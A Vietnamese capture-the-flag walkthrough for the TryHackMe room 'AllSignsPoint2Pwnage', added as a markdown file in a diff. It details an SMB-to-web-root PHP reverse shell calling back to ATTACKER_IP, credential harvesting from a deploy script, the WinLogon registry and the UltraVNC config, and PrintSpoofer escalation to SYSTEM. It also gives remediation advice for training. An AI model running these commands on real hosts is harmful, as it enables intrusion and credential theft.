@@ -1,0 +1,140 @@
+---
+title: 'AllSignsPoint2Pwnage'
+description: 'Một SMB share guest ghi được trùng với web root XAMPP, nên một PHP shell upload qua SMB được web thực thi cho RCE; credential vương vãi trong một deploy .bat, giá trị registry WinLogon AutoAdminLogon và một config UltraVNC, và SeImpersonatePrivilege bị lạm dụng bằng PrintSpoofer lên SYSTEM.'
+date: 2026-08-06
+platform: tryhackme
+room: 'AllSignsPoint2Pwnage'
+roomUrl: 'https://tryhackme.com/room/allsignspoint2pwnage'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'smb'
+  - 'windows'
+  - 'file-upload'
+  - 'autologon'
+  - 'privesc'
+vulnClasses:
+  - 'unrestricted file upload'
+  - 'hardcoded credentials'
+  - 'cleartext credentials in registry'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "AllSignsPoint2Pwnage" trên TryHackMe — một box Windows XAMPP. Một SMB share ghi được bởi guest thực chất là web root, nên một PHP shell upload qua SMB chạy khi được duyệt. Từ đó, credential vương vãi trong một deploy script, giá trị registry auto-logon của WinLogon và một config UltraVNC, và_ _`SeImpersonatePrivilege`_ _bị lạm dụng bằng PrintSpoofer để đạt SYSTEM._
+
+> AllSignsPoint2Pwnage là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Box này dùng flag `thm{...}`; flag và mọi credential khôi phục được hiển thị dưới dạng `THM{<redacted>}` / `<redacted>` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+**FTP** nặc danh `notice.txt` nói images chuyển sang một SMB share ẩn → **SMB guest** cho thấy `images$` là **READ/WRITE**, và nó trùng với `C:\xampp\htdocs\images` (**web root**) → upload một **PHP reverse shell** qua SMB và duyệt `/images/shell.php` để có **RCE** → đọc user flag trên desktop của `sign` → một share `Installs$` chứa một deploy `.bat` với **mật khẩu administrator hardcoded**, khóa registry `WinLogon` chứa một **mật khẩu AutoAdminLogon cleartext**, và `ultravnc.ini` chứa một mật khẩu VNC che giấu (giải bằng `vncpwd`) → `whoami /priv` cho thấy **`SeImpersonatePrivilege`** → **PrintSpoofer** cho một shell SYSTEM và admin flag.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy một host Windows chạy XAMPP (Apache/PHP), SMB, RDP, và UltraVNC:
+
+```text
+21/tcp   open  ftp    Microsoft ftpd   # anonymous allowed
+80/443   open  http   Apache 2.4.46 (Win64) PHP/7.4.11   # "Simple Slide Show" (XAMPP)
+139/445  open  smb
+3389/tcp open  rdp
+5900/tcp open  vnc    UltraVNC
+```
+
+`notice.txt` của FTP nặc danh trỏ tới một SMB share ẩn cho images.
+
+### **Lỗ hổng**
+
+Lỗi quyết định là một **SMB share ghi được bởi guest chính là web root**: upload SMB = file web thực thi được. Mọi thứ sau đó là vệ sinh credential hỏng và một escalation `SeImpersonate` kinh điển.
+
+<Callout type="insight">
+
+Share `images$` ghi vào `C:\xampp\htdocs\images`, mà Apache phục vụ tại `/images/`. Nên một `.php` bạn thả qua SMB dưới user `guest` chưa xác thực được **web server thực thi** khi bạn request — một unrestricted file upload biến thành RCE nhờ sự trùng lặp share/web-root. Xác nhận primitive với một `test.txt` vô hại (upload qua SMB, đọc qua HTTP) trước khi thả shell.
+
+</Callout>
+
+### **Bước 1 — share ghi được → web root → RCE (user flag)**
+
+```text
+nxc smb $IP -u guest -p '' --shares   # images$ = READ,WRITE
+# confirm overlap:
+smbclient //$IP/images$ -U guest -p '' -c 'put test.txt'
+curl http://$IP/images/test.txt       # -> hello  (SMB write == web file)
+# drop a PHP reverse shell and trigger it:
+msfvenom -p php/reverse_php LHOST=$ATTACKER_IP LPORT=4444 -f raw > shell.php
+smbclient //$IP/images$ -U guest -p '' -c 'put shell.php'
+nc -lvnp 4444 &
+curl http://$IP/images/shell.php      # -> shell
+# C:\Users\sign\Desktop> more user_flag.txt -> THM{<redacted>}
+```
+
+### **Bước 2 — thu thập credential vương vãi**
+
+Share `Installs$` và registry đầy bí mật:
+
+```text
+# deploy script hardcodes the administrator password:
+type C:\Installs\Install_www_and_deploy.bat
+# psexec ... -u administrator -p <redacted> xampp-...-installer.exe ...
+
+# WinLogon stores an AutoAdminLogon cleartext password for 'sign':
+reg query "HKLM\Software\Microsoft\Windows NT\CurrentVersion\WinLogon"
+# DefaultUsername=.\sign  DefaultPassword=<redacted>  AutoAdminLogon=0x1
+
+# UltraVNC config holds an obfuscated VNC password -> decode with vncpwd:
+vncpwd.exe "C:\Program Files\uvnc bvba\UltraVNC\ultravnc.ini"  # -> <redacted>
+```
+
+### **Bước 3 — SeImpersonatePrivilege → SYSTEM (admin flag)**
+
+```text
+C:\> whoami /priv   # SeImpersonatePrivilege  Enabled
+```
+
+`SeImpersonatePrivilege` là chiến thắng “potato” kinh điển. Upload PrintSpoofer qua cùng share và chạy nó:
+
+```text
+smbclient //$IP/images$ -U guest -p '' -c 'put PrintSpoofer64.exe'
+C:\xampp\htdocs\images> PrintSpoofer64.exe -i -c cmd.exe
+# -> NT AUTHORITY\SYSTEM
+# C:\Users\Administrator\Desktop> more admin_flag.txt -> THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một SMB share ghi được bởi guest trùng với web root cho một kẻ tấn công chưa xác thực upload và thực thi một PHP shell (RCE). Credential Administrator nằm cleartext trong một deploy script và registry WinLogon, và `SeImpersonatePrivilege` leo user web lên SYSTEM qua PrintSpoofer — xâm phạm host hoàn toàn, nhiều lần.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Không bao giờ để một share upload trùng với web root**, và đừng cấp quyền ghi cho `guest`. Phục vụ images chỉ-đọc từ một path không thực thi.
+- **Gỡ bỏ credential plaintext:** không mật khẩu trong file deploy `.bat`, không `AutoAdminLogon`/`DefaultPassword` trong registry (dùng vault; xoay mọi thứ bị lộ ở đây).
+- **Không lưu mật khẩu VNC khôi phục được**; che giấu của UltraVNC đảo ngược được.
+- **Giảm thiểu** **`SeImpersonatePrivilege`** trên service account và giữ host được vá chống các kỹ thuật potato.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Ánh xạ share tới URL.** Một SMB share ghi được là web root là RCE tức thì — test với một file text trước.
+- **Deploy script làm lộ mật khẩu admin.** Luôn đọc các installer `.bat`/`.ps1` bỏ lại trên đĩa.
+- **Registry giấu credential cleartext.** `WinLogon` `DefaultPassword` là một điểm loot Windows kinh điển.
+- **`SeImpersonatePrivilege`** **= SYSTEM.** PrintSpoofer/Potato biến nó thành chiến thắng một lệnh.
+
+AllSignsPoint2Pwnage đúng với cái tên — mọi cấu hình sai đều chỉ về cùng một kết cục. Cảm ơn đã đọc.
